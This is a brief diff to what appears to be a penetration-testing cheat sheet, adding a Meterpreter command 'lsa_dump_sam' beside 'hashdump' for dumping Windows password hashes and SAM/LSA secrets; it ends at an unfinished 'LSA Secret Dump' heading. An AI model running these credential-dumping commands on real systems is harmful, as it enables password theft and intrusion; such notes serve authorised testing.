@@ -17,3 +17,11 @@ meterpreter > bg
 ```
 meterpreter > hashdump
 ```
+
+#### More verbose hash dump
+```bash
+meterpreter > lsa_dump_sam
+```
+
+## LSA Secret Dump 
+``
